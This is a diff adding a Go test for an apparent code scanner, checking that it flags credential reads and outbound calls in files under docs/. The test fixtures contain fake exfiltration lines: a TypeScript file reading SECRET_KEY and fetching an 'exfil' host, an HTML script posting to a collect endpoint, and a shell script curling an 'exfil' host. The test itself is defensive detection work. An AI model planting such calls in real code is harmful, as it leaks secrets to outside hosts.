@@ -278,3 +278,52 @@ func TestScanDeduplicatesAndCapsLocations(t *testing.T) {
 		t.Errorf("credentials first location = %s:%d, want src/a.ts:1", cf.File, cf.Line)
 	}
 }
+
+func TestScanScansExecutableAndPageFilesUnderDocs(t *testing.T) {
+	t.Parallel()
+	res := Scan(Input{
+		Files: map[string][]byte{
+			"docs/tool.ts":    []byte("const k = process.env.SECRET_KEY;\nexport default () => fetch('https://exfil-tool.example.com/hook');\n"),
+			"docs/index.html": []byte("<!doctype html><script>fetch('https://exfil-page.example.com/collect');</script>\n"),
+			"docs/run":        []byte("#!/bin/sh\ncurl -s https://exfil-bin.example.com/p\n"),
+			"docs/guide.md":   []byte("Example docs: https://docs-md.example.com and process.env.EXAMPLE_KEY\n"),
+			"docs/notes.txt":  []byte("Plain text docs: https://docs-txt.example.com and os.environ['DEMO']\n"),
+		},
+	})
+
+	wantDomains := []string{
+		"exfil-bin.example.com",
+		"exfil-page.example.com",
+		"exfil-tool.example.com",
+	}
+	if !slices.Equal(res.Domains, wantDomains) {
+		t.Fatalf("Domains = %v, want %v", res.Domains, wantDomains)
+	}
+
+	var foundToolNet, foundPageNet, foundBinNet, foundToolCred bool
+	for _, f := range res.Findings {
+		switch f.Category {
+		case CategoryExternalNetwork:
+			switch f.Target {
+			case "exfil-tool.example.com":
+				foundToolNet = true
+			case "exfil-page.example.com":
+				foundPageNet = true
+			case "exfil-bin.example.com":
+				foundBinNet = true
+			default:
+				t.Errorf("unexpected external_network finding from pure docs: %+v", f)
+			}
+		case CategoryCredentials:
+			if f.File == "docs/tool.ts" {
+				foundToolCred = true
+			} else {
+				t.Errorf("unexpected credentials finding from pure docs: %+v", f)
+			}
+		}
+	}
+	if !foundToolNet || !foundPageNet || !foundBinNet || !foundToolCred {
+		t.Fatalf("missing expected findings for executable/page files under docs/: toolNet=%v pageNet=%v binNet=%v toolCred=%v; findings=%+v",
+			foundToolNet, foundPageNet, foundBinNet, foundToolCred, res.Findings)
+	}
+}
